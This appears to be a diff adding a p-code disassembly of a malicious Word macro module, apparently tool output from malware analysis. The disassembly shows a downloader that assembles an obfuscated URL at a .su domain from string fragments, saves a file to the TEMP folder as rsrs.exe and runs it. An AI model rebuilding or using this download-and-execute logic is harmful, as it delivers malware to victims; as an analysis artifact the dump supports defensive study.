@@ -1,0 +1,156 @@
+PCODE:project                                    , Decode          , project=1 source=d6b8ce8397d06d649bca003ded54e751fb35fa1b531c95cc603a8d8f22ffe845
+PCODE:ThisDocument                              , Decode          , compiled_size=767, body_size=14, lines=1, instructions=1
+PCODE:NewMacros: project identifier names unavailable; disassembly follows
+module: NewMacros
+kind: procedural
+stream: NewMacros
+compiled_size: 2933
+body_size: 590
+version: 151
+vba_version: 7
+big_endian: false
+is_64bit: false
+line_count: 52
+pcode_start: 0x00000927
+
+0x00000927: Line #0 flags=0x003c8048 length=34
+    0x00000927: LineCont data_len=24 04 00 10 00 06 00 10 00 0e 00 2c 00 13 00 2c 00 18 00 2c 00 1d 00 2c 00
+    0x00000943: FuncDefn operand=0x00000038
+Line #1: <blank>
+0x0000094f: Line #2 flags=0x00088122 length=6
+    0x0000094f: FuncDefn operand=0x00000118
+0x00000957: Line #3 flags=0x04088100 length=6
+    0x00000957: ArgsCall flags=0x40 id=0x023c argc=0
+0x0000095f: Line #4 flags=0x00088104 length=2
+    0x0000095f: EndSub
+0x00000967: Line #5 flags=0x00088122 length=6
+    0x00000967: FuncDefn operand=0x00000158
+0x0000096f: Line #6 flags=0x04088100 length=6
+    0x0000096f: ArgsCall flags=0x40 id=0x023a argc=0
+0x00000977: Line #7 flags=0x00088104 length=2
+    0x00000977: EndSub
+0x0000097f: Line #8 flags=0x00088122 length=6
+    0x0000097f: FuncDefn operand=0x00000198
+0x00000987: Line #9 flags=0x04088100 length=6
+    0x00000987: ArgsCall flags=0x40 id=0x023e argc=0
+0x0000098f: Line #10 flags=0x00088104 length=2
+    0x0000098f: EndSub
+Line #11: <blank>
+0x00000997: Line #12 flags=0x000c8122 length=6
+    0x00000997: FuncDefn operand=0x000001d8
+0x0000099f: Line #13 flags=0x00088000 length=8
+    0x0000099f: Dim opcode=0x005d
+    0x000009a1: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000238
+Line #14: <blank>
+0x000009a7: Line #15 flags=0x00088100 length=18
+    0x000009a7: LitStr text_len=4 "TEMP"
+    0x000009af: ArgsLd id=0x0248 argc=1
+    0x000009b5: St id=0x0246
+0x000009bf: Line #16 flags=0x00088100 length=48
+    0x000009bf: LitDI2 value=0
+    0x000009c3: Ld id=0x0244
+    0x000009c7: Ld id=0x0246
+    0x000009cb: LitStr text_len=1 "\\"
+    0x000009d1: Concat
+    0x000009d3: LitStr text_len=8 "rsrs.exe"
+    0x000009df: Concat
+    0x000009e1: LitDI2 value=0
+    0x000009e5: LitDI2 value=0
+    0x000009e9: ArgsCall flags=0x40 id=0x022c argc=5
+Line #17: <blank>
+0x000009ef: Line #18 flags=0x00088100 length=36
+    0x000009ef: Ld id=0x0246
+    0x000009f3: LitStr text_len=1 "\\"
+    0x000009f9: Concat
+    0x000009fb: LitStr text_len=8 "rsrs.exe"
+    0x00000a07: Concat
+    0x00000a09: Ld id=0x024c
+    0x00000a0d: ArgsCall flags=0x40 id=0x024a argc=2
+0x00000a17: Line #19 flags=0x00088104 length=2
+    0x00000a17: EndSub
+Line #20: <blank>
+0x00000a1f: Line #21 flags=0x00088122 length=6
+    0x00000a1f: FuncDefn operand=0x00000250
+Line #22: <blank>
+0x00000a27: Line #23 flags=0x00088104 length=2
+    0x00000a27: EndSub
+0x00000a2f: Line #24 flags=0x00088122 length=6
+    0x00000a2f: FuncDefn operand=0x00000290
+0x00000a37: Line #25 flags=0x00088100 length=4
+    0x00000a37: OnError opcode=0x00cc op_type=0x1 id=0x0000
+0x00000a3f: Line #26 flags=0x00088000 length=8
+    0x00000a3f: Dim opcode=0x005d
+    0x00000a41: VarDefn opcode=0x00f5 op_type=0x1 value=0x000002d0
+0x00000a47: Line #27 flags=0x00088000 length=8
+    0x00000a47: Dim opcode=0x005d
+    0x00000a49: VarDefn opcode=0x00f5 op_type=0x1 value=0x000002e8
+0x00000a4f: Line #28 flags=0x00088000 length=8
+    0x00000a4f: Dim opcode=0x005d
+    0x00000a51: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000300
+0x00000a57: Line #29 flags=0x00088000 length=8
+    0x00000a57: Dim opcode=0x005d
+    0x00000a59: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000318
+0x00000a5f: Line #30 flags=0x00088000 length=20
+    0x00000a5f: Dim opcode=0x005d
+    0x00000a61: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000330
+    0x00000a67: BoS opcode=0x0046 value=0x0000
+    0x00000a6b: Dim opcode=0x005d
+    0x00000a6d: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000348
+0x00000a77: Line #31 flags=0x00088100 length=18
+    0x00000a77: LitStr text_len=4 "TEMP"
+    0x00000a7f: ArgsLd id=0x0248 argc=1
+    0x00000a85: St id=0x0250
+0x00000a8f: Line #32 flags=0x00088100 length=26
+    0x00000a8f: Ld id=0x0250
+    0x00000a93: LitStr text_len=9 "\\rsrs.exe"
+    0x00000aa1: Concat
+    0x00000aa3: ArgsCall flags=0x40 id=0x025c argc=1
+0x00000aaf: Line #33 flags=0x00088000 length=8
+    0x00000aaf: Dim opcode=0x005d
+    0x00000ab1: VarDefn opcode=0x00f5 op_type=0x1 value=0x00000360
+0x00000ab7: Line #34 flags=0x00088100 length=82
+    0x00000ab7: LitStr text_len=5 "http:"
+    0x00000ac1: LitStr text_len=2 "//"
+    0x00000ac7: Concat
+    0x00000ac9: LitStr text_len=5 "keshm"
+    0x00000ad3: Concat
+    0x00000ad5: LitStr text_len=4 "oney"
+    0x00000add: Concat
+    0x00000adf: LitStr text_len=4 ".su/"
+    0x00000ae7: Concat
+    0x00000ae9: LitStr text_len=2 "ad"
+    0x00000aef: Concat
+    0x00000af1: LitStr text_len=3 "obe"
+    0x00000af9: Concat
+    0x00000afb: LitStr text_len=4 ".php"
+    0x00000b03: Concat
+    0x00000b05: St id=0x025e
+Line #35: <blank>
+0x00000b0f: Line #36 flags=0x00088100 length=26
+    0x00000b0f: Ld id=0x025e
+    0x00000b13: LitStr text_len=1 " "
+    0x00000b19: LitStr text_len=0 ""
+    0x00000b1d: ArgsLd id=0x0260 argc=3
+    0x00000b23: ArgsCall flags=0x00 id=0x0242 argc=1
+Line #37: <blank>
+0x00000b2f: Line #38 flags=0x00088104 length=2
+    0x00000b2f: EndSub
+Line #39: <blank>
+0x00000b37: Line #40 flags=0x00088122 length=6
+    0x00000b37: FuncDefn operand=0x00000378
+0x00000b3f: Line #41 flags=0x04088100 length=6
+    0x00000b3f: ArgsCall flags=0x40 id=0x023a argc=0
+0x00000b47: Line #42 flags=0x00088104 length=2
+    0x00000b47: EndSub
+0x00000b4f: Line #43 flags=0x00088122 length=6
+    0x00000b4f: FuncDefn operand=0x000003b8
+0x00000b57: Line #44 flags=0x04088100 length=6
+    0x00000b57: ArgsCall flags=0x40 id=0x023a argc=0
+0x00000b5f: Line #45 flags=0x00088104 length=2
+    0x00000b5f: EndSub
+Line #46: <blank>
+Line #47: <blank>
+Line #48: <blank>
+Line #49: <blank>
+Line #50: <blank>
+Line #51: <blank>
